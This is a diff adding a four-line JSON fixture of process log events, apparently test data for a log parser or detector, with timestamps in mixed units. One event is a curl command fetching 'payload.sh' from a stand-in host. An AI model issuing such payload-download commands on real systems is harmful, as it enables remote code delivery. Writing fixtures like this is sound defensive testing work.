@@ -1,0 +1,4 @@
+[
+  {"timestamp": 1704110400, "Image": "/usr/bin/curl", "CommandLine": "curl http://example.com/payload.sh"},
+  {"timestamp": 1704110405000, "Image": "/usr/bin/ls", "CommandLine": "ls -la"}
+]
